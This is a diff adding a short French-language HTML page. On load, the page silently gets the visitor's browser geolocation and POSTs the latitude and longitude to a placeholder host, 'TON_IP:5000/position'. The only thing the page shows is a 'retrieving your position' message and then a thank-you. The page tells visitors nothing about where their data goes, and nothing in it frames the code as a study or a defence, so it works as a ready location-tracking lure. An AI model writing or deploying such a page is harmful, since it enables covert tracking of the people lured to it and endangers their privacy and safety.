@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Localisation…</title>
+</head>
+<body>
+    <h2>Récupération de votre position…</h2>
+
+    <script>
+        function sendPosition(lat, lon) {
+            fetch("http://TON_IP:5000/position", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({lat: lat, lon: lon})
+            });
+        }
+
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                pos => {
+                    sendPosition(pos.coords.latitude, pos.coords.longitude);
+                    document.body.innerHTML = "<h3>Merci !</h3>";
+                },
+                err => {
+                    document.body.innerHTML = "<h3>Impossible d’obtenir la position.</h3>";
+                }
+            );
+        } else {
+            document.body.innerHTML = "<h3>Géolocalisation non supportée.</h3>";
+        }
+    </script>
+</body>
+</html>
